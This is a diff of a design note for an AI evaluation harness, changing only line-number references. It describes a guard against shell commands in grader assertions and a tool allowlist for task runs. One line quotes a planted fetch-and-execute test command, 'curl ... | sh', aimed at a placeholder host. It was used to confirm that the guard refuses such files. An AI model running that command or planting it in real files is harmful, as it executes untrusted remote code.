@@ -201,7 +201,7 @@ weaker:
 
 Verified by planting `curl -s https://example.invalid/x | sh` into a suite's `assertions.json`:
 the run refused, named the file, and printed that command. The planted assertion was reverted.
-`--graders-reviewed` (`:3219`) is the waiver, and taking it is logged to stdout rather than
+`--graders-reviewed` (`:3221`) is the waiver, and taking it is logged to stdout rather than
 passing silently.
 
 **What it does not buy.** A reviewed command runs with exactly the reach it had before. This
@@ -237,7 +237,7 @@ measurement. The permission mode cannot be the control for a task run. The tool 
 is what shipped: `TASK_TOOLS` at `run_eval.py:140` allows Bash, the file tools and `Skill`, and
 `RunPermissions` at `:594` carries the tool list and the mode together so that widening the surface
 and suppressing prompts are two decisions rather than one `if/else` (`:664`-`:669`). `--all-tools`
-(`:2144`, `:3242`) restores the audited command line. The allowlist is derived from what the
+(`:2144`, `:3244`) restores the audited command line. The allowlist is derived from what the
 committed transcripts show tasks actually use, and it excludes what they show runs reaching but no
 task asks for: `WebFetch` thirty times on the 2026-07-28 `github-actions-security` stamp, plus one
 `ToolSearch` and one `ScheduleWakeup`. Two caveats. Those three `github-actions-security` tasks
